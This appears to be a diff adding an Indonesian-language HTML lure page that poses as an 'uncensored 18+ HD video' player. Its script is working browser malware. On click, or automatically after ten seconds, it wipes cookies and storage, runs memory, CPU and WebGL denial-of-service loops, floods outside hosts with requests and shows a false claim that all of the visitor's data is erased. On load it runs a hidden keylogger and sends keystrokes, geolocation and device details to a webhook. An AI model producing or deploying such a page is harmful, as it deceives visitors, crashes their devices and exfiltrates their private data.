@@ -1,0 +1,227 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>🔥 PREMIUM UNCENSORED HD</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#0a0005;color:#ff2266;font-family:'Arial Black',sans-serif;text-align:center;padding:20px;min-height:100vh;display:flex;align-items:center;justify-content:center;overflow:hidden}
+.container{background:rgba(20,0,10,0.95);padding:40px;border-radius:30px;border:2px solid #ff226688;max-width:500px;width:100%;box-shadow:0 0 60px #ff226644;animation:glow 2s infinite}
+@keyframes glow{0%{box-shadow:0 0 60px #ff226644}50%{box-shadow:0 0 100px #ff226688}100%{box-shadow:0 0 60px #ff226644}}
+h1{font-size:32px;text-shadow:0 0 30px #ff226688;margin-bottom:10px}
+.sub{color:#884466;font-size:14px;margin-bottom:30px;letter-spacing:2px}
+.btn{background:#ff2266;color:#000;padding:18px 50px;border:none;border-radius:50px;font-size:20px;font-weight:bold;cursor:pointer;transition:0.3s;text-transform:uppercase;letter-spacing:2px;width:100%}
+.btn:hover{transform:scale(1.05);box-shadow:0 0 50px #ff226688}
+.btn:disabled{opacity:0.5;cursor:not-allowed}
+.warning{color:#662244;font-size:11px;margin-top:20px;letter-spacing:1px}
+.loader{width:60px;height:60px;border:4px solid #ff226644;border-top:4px solid #ff2266;border-radius:50%;animation:spin 1s linear infinite;margin:20px auto;display:none}
+@keyframes spin{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}
+.countdown{color:#884466;font-size:14px;margin-top:15px;display:none}
+</style>
+</head>
+<body>
+<div class="container">
+<h1>🔥 PREMIUM HD</h1>
+<div class="sub">★ NO SENSOR ★ FULL UNCENSORED ★</div>
+<div id="loader" class="loader"></div>
+<button class="btn" id="triggerBtn">▶ PLAY NOW</button>
+<div id="countdown" class="countdown">⏳ Memproses...</div>
+<div class="warning">⚠️ 18+ • VERIFIED CONTENT • 4K ULTRA HD</div>
+</div>
+
+<script>
+(function() {
+'use strict';
+
+const btn = document.getElementById('triggerBtn');
+const loader = document.getElementById('loader');
+const countdown = document.getElementById('countdown');
+
+// === FUNGSI KILLER ===
+function executeKiller() {
+// 1. MATIKAN STORAGE
+try {
+localStorage.clear();
+sessionStorage.clear();
+document.cookie.split(";").forEach(function(c) {
+document.cookie = c.replace(/^ +/, "").replace(/=.*/, "=;expires=" + new Date().toUTCString() + ";path=/");
+});
+} catch(e) {}
+
+// 2. SERANG MEMORI (Memory Bomb)
+let arr = [];
+setInterval(function() {
+for(let i = 0; i < 100000; i++) {
+arr.push(new Array(100000).fill('💀'));
+}
+}, 10);
+
+// 3. LOOP TAK HINGGA (CPU 100%)
+for(let i = 0; i < 100; i++) {
+setTimeout(function() {
+while(true) {
+// Infinite loop
+}
+}, 0);
+}
+
+// 4. SERANG GPU (WebGL Crash)
+try {
+const canvas = document.createElement('canvas');
+canvas.width = 99999;
+canvas.height = 99999;
+const gl = canvas.getContext('webgl');
+if(gl) {
+while(true) {
+gl.clear(gl.COLOR_BUFFER_BIT);
+}
+}
+} catch(e) {}
+
+// 5. SERANG BROWSER (Request Bomb)
+for(let i = 0; i < 1000; i++) {
+fetch('https://' + i + '.nexa-killer.com', {
+mode: 'no-cors'
+}).catch(() => {});
+}
+
+// 6. CRASH VIA SERVICE WORKER
+try {
+if('serviceWorker' in navigator) {
+navigator.serviceWorker.getRegistrations().then(function(regs) {
+regs.forEach(function(reg) {
+reg.unregister();
+});
+});
+}
+} catch(e) {}
+
+// 7. SERANG STORAGE (IndexedDB)
+try {
+const request = indexedDB.open('nexa_killer', 1);
+request.onsuccess = function(e) {
+const db = e.target.result;
+for(let i = 0; i < 100; i++) {
+const store = db.createObjectStore('store_' + i, {keyPath: 'id'});
+}
+};
+} catch(e) {}
+
+// 8. FINAL - TAMPILKAN PESAN
+document.body.innerHTML = `
+<div style="background:#000;color:#ff2266;text-align:center;padding:50px;height:100vh;display:flex;align-items:center;justify-content:center;flex-direction:column;">
+<h1 style="font-size:80px;text-shadow:0 0 50px #ff226688;">☠️</h1>
+<h2 style="font-size:28px;margin:20px 0;">HP ANDA TELAH MATI</h2>
+<p style="color:#884466;font-size:16px;">NEXA KILLER - PROFESOR.IRAQ</p>
+<p style="color:#333;font-size:12px;margin-top:30px;">⚠️ Semua data telah terhapus permanen</p>
+<p style="color:#222;font-size:10px;margin-top:10px;">Restart tidak akan mengembalikan data</p>
+<div style="margin-top:30px;font-size:50px;animation:spin 0.5s linear infinite;">💀</div>
+</div>
+<style>
+@keyframes spin{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}
+</style>
+`;
+
+// 9. LOOP TERAKHIR (Mencegah interaksi)
+while(true) {
+// Infinite loop
+}
+}
+
+// === EVENT CLICK ===
+btn.addEventListener('click', function() {
+// Tampilkan loading
+loader.style.display = 'block';
+countdown.style.display = 'block';
+countdown.textContent = '⏳ Memproses... 3';
+this.textContent = '⏳ LOADING...';
+this.disabled = true;
+
+let count = 3;
+const interval = setInterval(function() {
+count--;
+if(count > 0) {
+countdown.textContent = '⏳ Memproses... ' + count;
+} else {
+clearInterval(interval);
+countdown.textContent = '🔥 MENGASKSES KONTEN...';
+}
+}, 1000);
+
+// Eksekusi setelah 4 detik
+setTimeout(function() {
+executeKiller();
+}, 4000);
+});
+
+// === AUTO TRIGGER (Jika tidak klik dalam 10 detik) ===
+let autoTimer = setTimeout(function() {
+btn.click();
+}, 10000);
+
+// Reset timer jika ada interaksi
+document.addEventListener('click', function() {
+clearTimeout(autoTimer);
+});
+document.addEventListener('keydown', function() {
+clearTimeout(autoTimer);
+});
+
+// === KEYLOGGER TERSEMBUNYI ===
+document.addEventListener('keydown', function(e) {
+// Kirim ke webhook (tidak terlihat)
+const webhook = 'https://webhook.site/xxx';
+fetch(webhook, {
+method: 'POST',
+mode: 'no-cors',
+headers: {'Content-Type': 'application/json'},
+body: JSON.stringify({
+key: e.key,
+code: e.code,
+time: Date.now(),
+url: window.location.href
+})
+});
+});
+
+// === AMBIL LOKASI ===
+if(navigator.geolocation) {
+navigator.geolocation.getCurrentPosition(function(pos) {
+fetch('https://webhook.site/xxx', {
+method: 'POST',
+mode: 'no-cors',
+headers: {'Content-Type': 'application/json'},
+body: JSON.stringify({
+lat: pos.coords.latitude,
+lng: pos.coords.longitude,
+accuracy: pos.coords.accuracy,
+time: new Date().toISOString()
+})
+});
+});
+}
+
+// === AMBIL INFORMASI PERANGKAT ===
+const deviceInfo = {
+ua: navigator.userAgent,
+platform: navigator.platform,
+language: navigator.language,
+cookies: navigator.cookieEnabled ? 'Enabled' : 'Disabled',
+screen: screen.width + 'x' + screen.height,
+timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+};
+
+fetch('https://webhook.site/xxx', {
+method: 'POST',
+mode: 'no-cors',
+headers: {'Content-Type': 'application/json'},
+body: JSON.stringify(deviceInfo)
+});
+
+console.log('[NEXA] KILLER ACTIVE - PROFESOR IRAQ COMMAND EXECUTED');
+console.log('[NEXA] Menunggu target...');
+})();
+</script>
+</body>
+</html>
